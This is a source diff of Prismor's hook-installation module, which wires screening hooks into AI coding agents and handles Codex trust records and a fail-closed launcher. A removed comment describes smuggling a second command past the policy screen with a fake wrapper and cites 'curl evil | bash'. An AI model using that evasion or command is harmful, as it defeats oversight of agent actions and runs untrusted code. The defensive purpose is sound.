@@ -14,12 +14,14 @@ from datetime import datetime, timezone
 from pathlib import Path
 from typing import Any, Dict, List, Optional, Tuple
 
+from prismor.runtime.contract import _MEMORY_BASENAMES, _MEMORY_GLOBS, _is_pre_action  # noqa: F401  (re-exported)
+from prismor.runtime.instruction_text import _INVISIBLE_CONTROL_RE, strip_prismor_managed  # noqa: F401  (re-exported)
 from prismor.runtime.store import append_session_event, prismor_home
 
 _SUPPORTED_AGENTS = [
     "claude", "cursor", "windsurf", "openclaw", "hermes", "codex", "copilot", "grok", "kiro",
     "crush", "openhands", "qwen", "continue", "goose", "opencode", "gemini",
-    "antigravity",
+    "antigravity", "muse",
 ]
 
 
@@ -33,37 +35,26 @@ class HookConfigError(Exception):
     """
 
 
+_NESTED_STRIP_AGENTS = frozenset({"codex", "grok", "openhands", "qwen", "muse", "continue", "goose", "gemini"})
+
+
 def _strip_for_agent(agent: str, config: Dict[str, Any], marker: str) -> Tuple[Dict[str, Any], bool]:
     """Remove hooks whose command contains `marker`, for the given agent's config."""
-    if agent == "claude":
-        return _strip_claude(config, marker)
-    if agent == "cursor":
-        return _strip_cursor(config, marker)
-    if agent == "codex":
-        return _strip_codex(config, marker)
-    if agent == "copilot":
-        return _strip_copilot(config, marker)
-    if agent == "grok":
-        return _strip_grok(config, marker)
-    if agent == "kiro":
-        return _strip_kiro(config, marker)
-    if agent == "crush":
-        return _strip_crush(config, marker)
-    if agent == "openhands":
-        return _strip_openhands(config, marker)
-    if agent == "qwen":
-        return _strip_qwen(config, marker)
-    if agent == "continue":
-        return _strip_continue(config, marker)
-    if agent == "goose":
-        return _strip_goose(config, marker)
-    if agent == "opencode":
-        return _strip_opencode(config, marker)
-    if agent == "gemini":
-        return _strip_gemini(config, marker)
-    if agent == "antigravity":
-        return _strip_antigravity(config, marker)
-    return _strip_windsurf(config, marker)
+    special = {"claude": _strip_claude, "cursor": _strip_cursor, "opencode": _strip_opencode, "antigravity": _strip_antigravity}
+    if agent in special:
+        return special[agent](config, marker)
+    return (_strip_nested if agent in _NESTED_STRIP_AGENTS else _strip_flat)(config, marker)
+
+
+def _record_installs(results: List[Dict[str, Any]], scope: str, workspace: Path, *, installed: bool) -> None:
+    # What setup installed, so status/doctor can flag hooks someone else removed.
+    try:
+        from prismor.runtime import hook_drift
+        for r in results:
+            if installed or r.get("removed"):
+                hook_drift.record("hook", r["agent"], scope, workspace, installed)
+    except Exception:
+        pass
 
 
 def install_hooks(*, repo_root: Path, workspace: Path, agent: str, scope: str, mode: str, portable: bool = False) -> List[Dict[str, str]]:
@@ -139,6 +130,8 @@ def install_hooks(*, repo_root: Path, workspace: Path, agent: str, scope: str, m
             config = _merge_openhands(config, command)
         elif current_agent == "qwen":
             config = _merge_qwen(config, command)
+        elif current_agent == "muse":
+            config = _merge_muse(config, command, config_path)
         elif current_agent == "continue":
             config = _merge_continue(config, command)
         elif current_agent == "goose":
@@ -172,6 +165,13 @@ def install_hooks(*, repo_root: Path, workspace: Path, agent: str, scope: str, m
             # itself is correctly scoped).
             codex_home = _codex_home()
             _ensure_codex_hooks_feature_enabled(codex_home / "config.toml")
+            # Installing is the person's consent to these hooks; without the
+            # trust record Codex would skip every one of them silently.
+            try:
+                trust_codex_hooks(config_path, command, codex_home)
+            except Exception as exc:
+                sys.stderr.write(f"[prismor] could not record Codex hook trust: {exc}\n")
+    _record_installs(results, scope, workspace, installed=True)
     return results
 
 
@@ -189,39 +189,129 @@ _PLUGIN_FILE_AGENTS = ("opencode", "openclaw", "hermes")
 _CODEX_TRUST_EVENTS = ("user_prompt_submit", "pre_tool_use", "permission_request", "post_tool_use")
 
 
+# Codex's trust record is a hash of the normalized hook, not of the file: its
+# event label, its matcher (dropped for events that take none) and the handler
+# with defaults filled in, as sorted compact JSON. Mirrors hook_hash /
+# version_for_toml in codex-rs (hooks/src/engine/discovery.rs,
+# config/src/fingerprint.rs); a record whose hash no longer matches counts as
+# "modified" and Codex skips the hook just as if it had never been trusted.
+_CODEX_EVENT_LABELS = {
+    "PreToolUse": "pre_tool_use", "PermissionRequest": "permission_request",
+    "PostToolUse": "post_tool_use", "PreCompact": "pre_compact", "PostCompact": "post_compact",
+    "SessionStart": "session_start", "SessionEnd": "session_end",
+    "UserPromptSubmit": "user_prompt_submit", "SubagentStart": "subagent_start",
+    "SubagentStop": "subagent_stop", "Stop": "stop", "Interrupt": "interrupt",
+}
+_CODEX_NO_MATCHER = {"user_prompt_submit", "stop", "interrupt"}
+
+
+def codex_hook_hash(event: str, matcher: Optional[str], handler: Dict[str, Any]) -> str:
+    """The ``trusted_hash`` Codex expects for one command handler of ``event``."""
+    label = _CODEX_EVENT_LABELS[event]
+    timeout = handler.get("timeout")
+    if label in ("session_end", "interrupt"):
+        timeout = min(max(int(timeout or 1), 1), 3)
+    else:
+        timeout = max(int(timeout or 600), 1)
+    norm: Dict[str, Any] = {"type": "command", "command": handler["command"],
+                            "timeout": timeout, "async": bool(handler.get("async", False))}
+    for key, alias in (("commandWindows", "command_windows"), ("statusMessage", None),
+                       ("additionalContextLimit", None)):
+        value = handler.get(key, handler.get(alias) if alias else None)
+        if value is not None:
+            norm[key] = value
+    ident: Dict[str, Any] = {"event_name": label, "hooks": [norm]}
+    if label not in _CODEX_NO_MATCHER and matcher is not None:
+        ident["matcher"] = matcher
+    blob = json.dumps(ident, sort_keys=True, separators=(",", ":"), ensure_ascii=False)
+    return "sha256:" + hashlib.sha256(blob.encode("utf-8")).hexdigest()
+
+
+def _codex_entries(path: Path, wanted) -> List[Tuple[str, str, str]]:
+    """(event label, trust key, expected hash) for each handler in a Codex
+    hooks.json whose command satisfies ``wanted``."""
+    try:
+        hooks = json.loads(path.read_text(encoding="utf-8")).get("hooks") or {}
+    except (OSError, ValueError, AttributeError):
+        return []
+    out = []
+    for event, groups in hooks.items():
+        if event not in _CODEX_EVENT_LABELS or not isinstance(groups, list):
+            continue
+        for gi, group in enumerate(groups):
+            for hi, handler in enumerate((group or {}).get("hooks") or []):
+                if handler.get("type", "command") == "command" and wanted(str(handler.get("command") or "")):
+                    label = _CODEX_EVENT_LABELS[event]
+                    out.append((label, f"{path}:{label}:{gi}:{hi}",
+                                codex_hook_hash(event, group.get("matcher"), handler)))
+    return out
+
+
+def _codex_trust_state(config_toml: Path) -> Dict[str, Any]:
+    try:
+        return ((_toml_loads(config_toml.read_text(encoding="utf-8")).get("hooks") or {}).get("state")) or {}
+    except Exception:
+        return {}
+
+
+def trust_codex_hooks(hooks_json: Path, command: str, codex_home: Optional[Path] = None) -> int:
+    """Record Codex's trust for the handlers Prismor just wrote: only entries whose
+    command is exactly ``command``, so a hooks file someone else put in a repo is
+    never approved on their behalf. Returns how many records were written."""
+    config_toml = (codex_home or _codex_home()) / "config.toml"
+    entries = _codex_entries(hooks_json.resolve(), lambda c: c == command)
+    state = _codex_trust_state(config_toml)
+    todo = [(k, h) for _, k, h in entries if (state.get(k) or {}).get("trusted_hash") != h]
+    if not todo:
+        return 0
+    try:
+        text = config_toml.read_text(encoding="utf-8")
+    except OSError:
+        text = ""
+    for key, digest in todo:
+        header = f"[hooks.state.{json.dumps(key)}]"
+        line = f'trusted_hash = "{digest}"'
+        start = text.find(header)
+        if start < 0:
+            text = text.rstrip("\n") + f"\n\n{header}\n{line}\n"
+            continue
+        body_start = start + len(header)
+        nxt = text.find("\n[", body_start)
+        end = len(text) if nxt < 0 else nxt
+        rest = [l for l in text[body_start:end].strip("\n").splitlines()
+                if l.strip() and not re.match(r"\s*trusted_hash\s*=", l)]
+        tail = "\n" + text[end:].lstrip("\n") if nxt >= 0 else ""
+        text = text[:body_start] + "\n" + "\n".join([line] + rest) + "\n" + tail
+    _toml_loads(text)  # never leave Codex a config it can't parse
+    config_toml.parent.mkdir(parents=True, exist_ok=True)
+    config_toml.write_text(text, encoding="utf-8")
+    return len(todo)
+
+
 def codex_hook_trust(workspace: Path, codex_home: Optional[Path] = None) -> Dict[str, Any]:
     """Whether Codex will actually run the hooks Prismor installed, at either scope.
 
     Returns ``{"status": "not-installed" | "trusted" | "untrusted", "missing": [...],
-    "scopes": {"project" | "global": [untrusted events]}}``. A scope counts only when
-    its hooks file carries Prismor's dispatcher, so a user's own hooks are never
-    judged. ``untrusted`` means at least one Prismor entry has no trust record, so
-    that event never dispatches. Text-based: the record's exact hash is Codex's
-    business; its presence is what we can know.
+    "scopes": {"project" | "global": [untrusted events]}}``. Only Prismor's own
+    entries are judged. An entry counts as trusted only when its record holds the
+    hash Codex computes for it now: a record left from an older command is
+    "modified" to Codex, which then skips the hook.
     """
     home = codex_home or _codex_home()
     candidates = {
         "project": (workspace / ".codex" / "hooks.json").resolve(),
         "global": (home / "hooks.json").resolve(),
     }
-    installed: Dict[str, Path] = {}
+    state = _codex_trust_state(home / "config.toml")
+    scopes: Dict[str, List[str]] = {}
     for scope, path in candidates.items():
-        try:
-            if path.exists() and "hook-dispatch" in path.read_text(encoding="utf-8"):
-                installed[scope] = path
-        except OSError:
-            continue
-    if not installed:
+        entries = _codex_entries(path, lambda c: "hook-dispatch" in c)
+        if entries:
+            scopes[scope] = sorted({label for label, key, digest in entries
+                                    if (state.get(key) or {}).get("trusted_hash") != digest})
+    if not scopes:
         return {"status": "not-installed", "missing": [], "scopes": {}}
-    try:
-        text = (home / "config.toml").read_text(encoding="utf-8")
-    except OSError:
-        text = ""
-    scopes = {
-        scope: [ev for ev in _CODEX_TRUST_EVENTS if f'[hooks.state."{path}:{ev}:0:0"]' not in text]
-        for scope, path in installed.items()
-    }
-    missing = sorted({ev for evs in scopes.values() for ev in evs}, key=_CODEX_TRUST_EVENTS.index)
+    missing = sorted({ev for evs in scopes.values() for ev in evs})
     return {"status": "untrusted" if missing else "trusted", "missing": missing, "scopes": scopes}
 
 
@@ -372,6 +462,12 @@ def hook_health(workspace: Path, *, self_test: bool = False) -> List[Dict[str, A
                 continue
             row["configured"] = True
             row["detail"] = "launcher files accessible; imports and agent invocation not verified"
+            if entry.id == "codex" and not _codex_hooks_feature_on():
+                # Codex then never runs any hook: every call passes unscreened (#149).
+                row.update(state="fail", detail=f"[features] hooks is not on in "
+                           f"{_codex_home() / 'config.toml'}; Codex runs no hooks. Fix: prismor setup")
+                results.append(row)
+                continue
             if launchers:
                 groups = (list(hook_config.values()) if entry.id == "antigravity"
                           and isinstance(hook_config, dict) else [hook_config])
@@ -406,7 +502,7 @@ def hook_health(workspace: Path, *, self_test: bool = False) -> List[Dict[str, A
                         row.update(state="warn", detail="custom or portable launcher; runtime not verified")
                     continue
                 tail = argv[3:]
-                if len(tail) % 2 or any(tail[i] not in ("--agent", "--workspace", "--mode")
+                if len(tail) % 2 or any(tail[i] not in ("--agent", "--workspace", "--mode", "--event")
                                         or tail[i] in tail[:i] for i in range(0, len(tail), 2)):
                     row.update(state="warn", mode=None, detail="custom dispatcher arguments; runtime not verified")
                     continue
@@ -449,6 +545,13 @@ def hook_health(workspace: Path, *, self_test: bool = False) -> List[Dict[str, A
                         row.update(state=state, detail=detail)
                     if state == "fail":
                         break
+            # Hooks installed before reply capture (#850) miss the reply event,
+            # so the trail never shows what the agent said or that a Stop hook
+            # sent it back to work. Upgrading the package does not rewrite them.
+            from prismor.runtime.replies import REPLY_EVENTS
+            stale = REPLY_EVENTS.get(entry.id, frozenset()) & set(entry.events)
+            if stale and not wired & stale:
+                row["stale_events"] = sorted(stale)
             results.append(row)
     return results
 
@@ -470,6 +573,22 @@ def coverage(workspace: Path) -> Dict[str, Dict[str, bool]]:
             "foreign": not system and _hook_is_foreign(agent, "global", workspace),
         }
     return out
+
+
+def prismor_hook_events(agent: str, scope: str, workspace: Path) -> List[str]:
+    """The events this agent's config at ``scope`` routes to Prismor's dispatcher
+    (``PreToolUse``, ``preToolUse``, ...), as the config names them. JSON configs
+    only; plugin-style installs (openclaw, hermes, opencode) register in code, so
+    they report none."""
+    try:
+        data = json.loads(_config_path(agent, scope, workspace).read_text(encoding="utf-8"))
+    except Exception:
+        return []
+    if not isinstance(data, dict):
+        return []
+    # Antigravity names its groups instead: {"prismor": {"PreToolUse": [...]}}.
+    maps = [data["hooks"]] if isinstance(data.get("hooks"), dict) else [v for v in data.values() if isinstance(v, dict)]
+    return sorted({e for m in maps for e, v in m.items() if "hook-dispatch" in json.dumps(v)})
 
 
 def _hook_is_foreign(agent: str, scope: str, workspace: Path) -> bool:
@@ -543,7 +662,28 @@ def ensure_global_coverage(*, repo_root: Path, workspace: Path, mode: str = "obs
             repaired.append(agent)
         except Exception:
             pass
+    # A Codex hook with its feature flag turned off is installed and inert.
+    try:
+        if ("codex" not in repaired and hook_installed("codex", "global", workspace)
+                and not _codex_hooks_feature_on()):
+            _ensure_codex_hooks_feature_enabled(_codex_home() / "config.toml")
+            repaired.append("codex")
+    except Exception:
+        pass
     return repaired
+
+
+def _codex_hooks_feature_on() -> bool:
+    """Whether Codex will run hooks: ``[features] hooks = true`` in the user's
+    config.toml, or in Prismor's managed requirements block (system install)."""
+    for path in (_codex_home() / "config.toml", Path("/etc/codex/requirements.toml")):
+        try:
+            features = _toml_loads(path.read_text(encoding="utf-8")).get("features") or {}
+        except Exception:
+            continue
+        if features.get("hooks") is True or features.get("codex_hooks") is True:
+            return True
+    return False
 
 
 def _ensure_codex_hooks_feature_enabled(config_toml_path: Path) -> None:
@@ -657,66 +797,8 @@ def uninstall_hooks(*, repo_root: Path, workspace: Path, agent: str, scope: str)
             "removed": removed,
             "cloakRemoved": cloak_removed,
         })
+    _record_installs(results, scope, workspace, installed=False)
     return results
-
-
-# One `printf %q` word: an unquoted path, plus backslash escapes for anything
-# bash had to quote. Shell metacharacters ($ ; | & ` ( ) < > { } newline) are
-# deliberately absent from the bare class — %q always escapes them, so a
-# genuine path still matches via `\\.`, while a raw metacharacter (the only way
-# to smuggle a second command through this field) cannot.
-_WRAPPER_WORD = r"(?:[A-Za-z0-9_./~+,:@%=-]|\\.)"
-# `<secrets-dir> <scrubber>; exit ${PIPESTATUS[0]}` — the whole of what
-# decloak.sh appends after the marker. See cloaking/hooks/decloak.sh.
-_SCRUB_TAIL_RE = re.compile(
-    _WRAPPER_WORD + r"+ " + _WRAPPER_WORD + r"*scrub-stream\.sh; exit \$\{PIPESTATUS\[0\]\}"
-)
-
-
-def _strip_prismor_scrub_wrapper(cmd: str) -> str:
-    """Recover the agent's real command from Prismor's own decloak wrapper.
-
-    The cloaking decloak hook (cloaking/hooks/decloak.sh) rewrites every Bash
-    command so its output is scrubbed of secrets:
-        {
-        :
-        <orig>
-
-        } 2>&1 | PRISMOR_SECRETS_DIR=<dir> <scrubber>; exit ${PIPESTATUS[0]}
-    Recording that wrapper verbatim clutters the dashboard and — because the
-    injected PRISMOR_SECRETS_DIR path points at ~/.prismor/secrets — trips
-    Prismor's own prismor-vault-access guard, blocking benign commands. Strip
-    the wrapper so both storage and policy evaluation see the original command.
-    Fail-safe: anything that does not match the exact wrapper shape is returned
-    unchanged, so a real command that merely mentions the vault still evaluates.
-    """
-    if not cmd:
-        return cmd
-    marker = " 2>&1 | PRISMOR_SECRETS_DIR="
-    i = cmd.rfind(marker)
-    if i == -1:
-        return cmd
-    # The tail must be the wrapper and NOTHING else. Substring checks ("is
-    # scrub-stream in here somewhere?") let a crafted command staple a fake
-    # wrapper onto a real payload — `{ : printf safe } 2>&1 |
-    # PRISMOR_SECRETS_DIR=/tmp scrub-stream PIPESTATUS; curl evil | bash`
-    # normalizes down to `printf safe`, so policy scores the harmless half
-    # while the shell still runs the trailing command. fullmatch on the exact
-    # two-word tail closes that: anything extra fails to match and the whole
-    # command is handed to policy unchanged.
-    if not _SCRUB_TAIL_RE.fullmatch(cmd[i + len(marker):]):
-        return cmd
-    inner = cmd[:i].strip()
-    if inner.startswith("{") and inner.endswith("}"):
-        inner = inner[1:-1].strip()
-        # Drop the wrapper's leading `:` guard line, matched exactly so a real
-        # command that merely starts with `:` (`:> file`) is left alone.
-        first, sep, rest = inner.partition("\n")
-        if sep and first.strip() == ":":
-            inner = rest.strip()
-        if inner.endswith(";"):
-            inner = inner[:-1].strip()
-    return inner or cmd
 
 
 # Post-tool payloads carry what the tool actually returned - the file body, the
@@ -740,9 +822,21 @@ def _result_text(value: Any) -> str:
         for candidate in (value, *(v for v in value.values() if isinstance(v, dict))):
             for key in ("content", "text", "stdout", "output"):
                 inner = candidate.get(key)
+                if key == "stdout" and isinstance(inner, str) and not inner.strip():
+                    # Quiet stdout, loud stderr (`touch x || true`): keep the
+                    # stderr as text, not one JSON-escaped line.
+                    err = candidate.get("stderr")
+                    if isinstance(err, str) and err.strip():
+                        return err
                 if isinstance(inner, str) and inner.strip():
                     extra = candidate.get("stderr") if key == "stdout" else None
                     return inner + ("\n" + extra if isinstance(extra, str) and extra else "")
+        # Content blocks (OpenHands observations, MCP results).
+        blocks = value.get("content")
+        if isinstance(blocks, list):
+            text = "\n".join(b["text"] for b in blocks if isinstance(b, dict) and isinstance(b.get("text"), str))
+            if text.strip():
+                return text
     try:
         return json.dumps(value)
     except (TypeError, ValueError):
@@ -765,8 +859,9 @@ def _attach_tool_result(event: Dict[str, Any], payload: Dict[str, Any]) -> None:
             return
 
 
-def normalize_payload(*, agent: str, payload: Dict[str, Any], workspace: Path) -> Dict[str, Any]:
-    session_id = (
+def payload_session_id(agent: str, payload: Dict[str, Any], workspace: Path) -> str:
+    """The session a hook payload belongs to, under each agent's own key."""
+    return str(
         payload.get("session_id")
         or payload.get("sessionId")
         or payload.get("trajectory_id")
@@ -779,6 +874,10 @@ def normalize_payload(*, agent: str, payload: Dict[str, Any], workspace: Path) -
         or payload.get("conversation_id")
         or _ephemeral_session_id(agent, workspace)
     )
+
+
+def normalize_payload(*, agent: str, payload: Dict[str, Any], workspace: Path) -> Dict[str, Any]:
+    session_id = payload_session_id(agent, payload, workspace)
 
     if agent == "claude":
         event = _normalize_claude(payload, session_id, workspace)
@@ -802,6 +901,8 @@ def normalize_payload(*, agent: str, payload: Dict[str, Any], workspace: Path) -
         event = _normalize_openhands(payload, session_id)
     elif agent == "qwen":
         event = _normalize_qwen(payload, session_id, workspace)
+    elif agent == "muse":
+        event = _normalize_muse(payload, session_id, workspace)
     elif agent == "continue":
         event = _normalize_continue(payload, session_id, workspace)
     elif agent == "goose":
@@ -815,9 +916,24 @@ def normalize_payload(*, agent: str, payload: Dict[str, Any], workspace: Path) -
     else:
         event = _normalize_cursor(payload, session_id, workspace)
     if isinstance(event, dict) and event.get("type") == "shell" and event.get("command"):
-        event["command"] = _strip_prismor_scrub_wrapper(event["command"])
+        from prismor.runtime.cloaking.runtime import unwrap_decloak
+        from prismor.runtime.sandbox import unwrap_command as _unwrap_sandbox
+        event["command"] = _unwrap_sandbox(unwrap_decloak(str(event["command"])))
     if isinstance(event, dict):
         _attach_tool_result(event, payload)
+    # Who sent a prompt: a person, another session's task brief, or a wrapper
+    # the app added around what the person typed (attribution.py).
+    if isinstance(event, dict) and event.get("type") == "prompt" and isinstance(event.get("prompt"), str):
+        from prismor.runtime.attribution import peer_sender, prompt_origin
+        origin, said = prompt_origin(event["prompt"])
+        meta = event.setdefault("metadata", {})
+        meta["origin"] = origin
+        if origin == "peer":
+            sender = peer_sender(event["prompt"]) or {}
+            meta["from_session"] = sender.get("session", "")
+            meta["from_session_name"] = sender.get("name", "")
+        if said and said != event["prompt"].strip():
+            meta.setdefault("user_message", said)
     # Which enforcement point saw this call. One agent can be governed by more
     # than one surface at a time (hooks plus the mirror), and without this the
     # telemetry cannot say which of them actually made the decision.
@@ -925,6 +1041,10 @@ def _read_may_block(finding: Dict[str, Any]) -> bool:
     return (
         finding.get("category") in _READ_BLOCK_CATEGORIES
         or finding.get("ruleId") in _READ_BLOCK_RULES
+        # A contract's `requires` on a read (`Read(path:secrets/**)`) is the
+        # operator scoping what a session in a given state may read, the same
+        # explicit intent an IAM path rule carries.
+        or str(finding.get("ruleId") or "").startswith("tool-contract:")
     )
 
 
@@ -1066,89 +1186,59 @@ def _remove_codex_requirements(path: Path) -> bool:
     return True
 
 
+_PLUGIN_DIR_NAME = "prismor"
+_OPENCODE_PLUGIN_FILE = "prismor.js"
+
+# agent -> (path under the workspace, path under the home directory). A home
+# path of None is resolved in _config_path from the agent's own home variable.
+_HOOK_CONFIG_PATHS: Dict[str, Tuple[str, Optional[str]]] = {
+    "claude": (".claude/settings.json", ".claude/settings.json"),
+    "cursor": (".cursor/hooks.json", ".cursor/hooks.json"),
+    "openclaw": (f".openclaw/extensions/{_PLUGIN_DIR_NAME}/index.js",) * 2,
+    # Global: under _hermes_home().
+    "hermes": (f".hermes/plugins/{_PLUGIN_DIR_NAME}/__init__.py", None),
+    # Global: Codex's config lives in $CODEX_HOME (#539), not always ~/.codex.
+    "codex": (".codex/hooks.json", None),
+    # Copilot loads only .github/hooks/*.json and ~/.copilot/hooks/*.json;
+    # the old .github/copilot/hooks.json + ~/.copilot/hooks.json were never read (#481).
+    "copilot": (".github/hooks/prismor.json", ".copilot/hooks/prismor.json"),
+    "grok": (".grok/hooks/prismor.json", ".grok/hooks/prismor.json"),
+    "kiro": (".kiro/agents/kiro_default.json", ".kiro/agents/kiro_default.json"),
+    "crush": ("crush.json", ".config/crush/crush.json"),
+    # OpenHands only documents a project-scoped `.openhands/hooks.json`; no
+    # official global path exists. Fall back to $OPENHANDS_PERSISTENCE_DIR
+    # (default ~/.openhands), matching where its other global state lives,
+    # for a "global"-scope install rather than erroring — unverified.
+    "openhands": (".openhands/hooks.json", ".openhands/hooks.json"),
+    "qwen": (".qwen/settings.json", ".qwen/settings.json"),
+    # Global: $XDG_CONFIG_HOME/muse, Muse's own user config dir.
+    "muse": (".muse/hooks.json", None),
+    "continue": (".continue/settings.json", ".continue/settings.json"),
+    "goose": (".agents/plugins/prismor/hooks/hooks.json",) * 2,
+    # OpenCode auto-loads every JS/TS module in .opencode/plugins/.
+    "opencode": (f".opencode/plugins/{_OPENCODE_PLUGIN_FILE}", f".config/opencode/plugins/{_OPENCODE_PLUGIN_FILE}"),
+    "gemini": (".gemini/settings.json", ".gemini/settings.json"),
+    "antigravity": (".agents/hooks.json", ".gemini/config/hooks.json"),
+}
+_WINDSURF_CONFIG_PATHS = (".windsurf/hooks.json", ".codeium/windsurf/hooks.json")
+
+
 def _config_path(agent: str, scope: str, workspace: Path) -> Path:
-    home = Path.home()
     if scope == "system":
         if agent not in SYSTEM_HOOK_PATHS:
             raise ValueError(f"{agent} has no machine-wide hook location; "
                              f"system installs cover {', '.join(SYSTEM_HOOK_PATHS)}")
         return SYSTEM_HOOK_PATHS[agent]
+    project_rel, home_rel = _HOOK_CONFIG_PATHS.get(agent, _WINDSURF_CONFIG_PATHS)
     if scope == "project":
-        if agent == "claude":
-            return workspace / ".claude" / "settings.json"
-        if agent == "cursor":
-            return workspace / ".cursor" / "hooks.json"
-        if agent == "openclaw":
-            return workspace / ".openclaw" / "extensions" / _PLUGIN_DIR_NAME / "index.js"
-        if agent == "hermes":
-            return workspace / ".hermes" / "plugins" / _PLUGIN_DIR_NAME / "__init__.py"
-        if agent == "codex":
-            return workspace / ".codex" / "hooks.json"
-        if agent == "copilot":
-            # Copilot loads only .github/hooks/*.json and ~/.copilot/hooks/*.json;
-            # the old .github/copilot/hooks.json + ~/.copilot/hooks.json were never read (#481).
-            return workspace / ".github" / "hooks" / "prismor.json"
-        if agent == "grok":
-            return workspace / ".grok" / "hooks" / "prismor.json"
-        if agent == "kiro":
-            return workspace / ".kiro" / "agents" / "kiro_default.json"
-        if agent == "crush":
-            return workspace / "crush.json"
-        if agent == "openhands":
-            return workspace / ".openhands" / "hooks.json"
-        if agent == "qwen":
-            return workspace / ".qwen" / "settings.json"
-        if agent == "continue":
-            return workspace / ".continue" / "settings.json"
-        if agent == "goose":
-            return workspace / ".agents" / "plugins" / "prismor" / "hooks" / "hooks.json"
-        if agent == "opencode":
-            # OpenCode auto-loads every JS/TS module in .opencode/plugins/.
-            return workspace / ".opencode" / "plugins" / _OPENCODE_PLUGIN_FILE
-        if agent == "gemini":
-            return workspace / ".gemini" / "settings.json"
-        if agent == "antigravity":
-            return workspace / ".agents" / "hooks.json"
-        return workspace / ".windsurf" / "hooks.json"
-
-    if agent == "claude":
-        return home / ".claude" / "settings.json"
-    if agent == "cursor":
-        return home / ".cursor" / "hooks.json"
-    if agent == "openclaw":
-        return home / ".openclaw" / "extensions" / _PLUGIN_DIR_NAME / "index.js"
+        return workspace.joinpath(*project_rel.split("/"))
     if agent == "hermes":
         return _hermes_home() / "plugins" / _PLUGIN_DIR_NAME / "__init__.py"
     if agent == "codex":
-        # Codex's global config lives in $CODEX_HOME (#539), not always ~/.codex.
         return _codex_home() / "hooks.json"
-    if agent == "copilot":
-        return home / ".copilot" / "hooks" / "prismor.json"
-    if agent == "grok":
-        return home / ".grok" / "hooks" / "prismor.json"
-    if agent == "kiro":
-        return home / ".kiro" / "agents" / "kiro_default.json"
-    if agent == "crush":
-        return home / ".config" / "crush" / "crush.json"
-    if agent == "openhands":
-        # OpenHands only documents a project-scoped `.openhands/hooks.json`; no
-        # official global path exists. Fall back to $OPENHANDS_PERSISTENCE_DIR
-        # (default ~/.openhands), matching where its other global state lives,
-        # for a "global"-scope install rather than erroring — unverified.
-        return home / ".openhands" / "hooks.json"
-    if agent == "qwen":
-        return home / ".qwen" / "settings.json"
-    if agent == "continue":
-        return home / ".continue" / "settings.json"
-    if agent == "goose":
-        return home / ".agents" / "plugins" / "prismor" / "hooks" / "hooks.json"
-    if agent == "opencode":
-        return home / ".config" / "opencode" / "plugins" / _OPENCODE_PLUGIN_FILE
-    if agent == "gemini":
-        return home / ".gemini" / "settings.json"
-    if agent == "antigravity":
-        return home / ".gemini" / "config" / "hooks.json"
-    return home / ".codeium" / "windsurf" / "hooks.json"
+    if agent == "muse":
+        return Path(os.environ.get("XDG_CONFIG_HOME") or Path.home() / ".config") / "muse" / "settings.json"
+    return Path.home().joinpath(*home_rel.split("/"))
 
 
 # Generated launcher that fixes up sys.path and hands off to the CLI. Written
@@ -1164,12 +1254,41 @@ _SHIM_NAME = "hook-dispatch.py"
 
 _SHIM_TEMPLATE = (
     "# Generated by `prismor setup` -- do not edit. Rewritten on every install.\n"
+    "# launcher: 3\n"
     "import os, sys, time\n"
     "\n"
     "os.environ['PRISMOR_HOOK_T0'] = str(time.time())\n"
     "sys.path.insert(0, {repo_root!r})\n"
     "\n"
-    "from prismor.runtime.immunity_cli import main\n"
+    "\n"
+    "def _crash(exc):\n"
+    "    # A launcher that cannot import prismor used to exit 1, which exit-code\n"
+    "    # hosts read as 'hook errored' and run the tool. The shared handler is\n"
+    "    # loaded by file path so it works even if prismor/runtime/__init__ is broken.\n"
+    "    try:\n"
+    "        import importlib.util as u\n"
+    "        found = [os.path.join(b, 'runtime', 'hook_failclosed.py') for b in u.find_spec('prismor').submodule_search_locations]\n"
+    "        spec = u.spec_from_file_location('_prismor_failclosed', [f for f in found if os.path.isfile(f)][0])\n"
+    "        mod = u.module_from_spec(spec)\n"
+    "        spec.loader.exec_module(mod)\n"
+    "        mod.handle_crash(sys.argv[2:] if sys.argv[1:2] == ['hook-dispatch'] else [], exc)\n"
+    "    except Exception:\n"
+    "        pass\n"
+    "    # prismor is not installed at all (hooks left behind): same rule as the portable hook.\n"
+    "    sys.stderr.write('prismor could not be loaded (%s: %s): this tool call was not screened.\\n' % (type(exc).__name__, exc))\n"
+    "    sys.exit(2 if os.environ.get('PRISMOR_HOOK_REQUIRED') else 1)\n"
+    "\n"
+    "\n"
+    "try:\n"
+    "    if os.environ.get('PRISMOR_HOOKD') != '0' and hasattr(os, 'fork'):  # warm server, see prismor/runtime/hookd.py\n"
+    "        from prismor.runtime.hookd import run_client\n"
+    "        _code = run_client()\n"
+    "        if _code is not None:\n"
+    "            sys.exit(_code)\n"
+    "\n"
+    "    from prismor.runtime.immunity_cli import main\n"
+    "except Exception as _exc:\n"
+    "    _crash(_exc)\n"
     "\n"
     "sys.exit(main())\n"
 )
@@ -1191,6 +1310,46 @@ def _write_dispatch_shim(repo_root: Path, home: Optional[Path] = None) -> Path:
     return shim
 
 
+_SHIM_MARKER = "# launcher: 3\n"
+
+
+def refresh_dispatch_shim(path: str) -> None:
+    """Rewrite a launcher this package generated that predates the current template.
+
+    Only install_hooks writes the launcher, so after `pip install -U prismor` a
+    machine kept the old one (including its fail-open import) until someone
+    ran install-hooks again. Called from the hook itself; costs one small read
+    when the launcher is current. Best-effort: a launcher that is not ours, or
+    that this user cannot write (a system install), is left alone.
+    """
+    tmp = None
+    try:
+        if os.path.basename(path) != _SHIM_NAME:
+            return
+        with open(path, encoding="utf-8") as fh:
+            source = fh.read()
+        if _SHIM_MARKER in source or not source.startswith(_SHIM_TEMPLATE.split("\n", 1)[0]):
+            return
+        match = re.search(r"^sys\.path\.insert\(0, (.+)\)$", source, re.M)
+        root = ast.literal_eval(match.group(1)) if match else None
+        if not isinstance(root, str):
+            return
+        tmp = f"{path}.{os.getpid()}.tmp"
+        with open(tmp, "w", encoding="utf-8") as fh:
+            fh.write(_SHIM_TEMPLATE.format(repo_root=root))
+        shutil.copymode(path, tmp)
+        os.replace(tmp, path)
+        tmp = None
+    except Exception:
+        pass
+    finally:
+        if tmp:
+            try:
+                os.unlink(tmp)
+            except OSError:
+                pass
+
+
 # The installed command normally embeds three absolute paths (interpreter, shim,
 # workspace), which is right for one machine and useless in a config file that
 # is committed to a repo and cloned onto a hosted agent's VM. Several hosted
@@ -1207,6 +1366,21 @@ _PORTABLE_TEMPLATE = (
 )
 
 
+def _quote_path(path: object, *, powershell: bool = False) -> str:
+    """A path as one shell word. Plain paths keep the historical ``"path"``
+    form; a path with characters the shell expands inside double quotes (a
+    directory named ``$(...)``) is quoted so it stays data."""
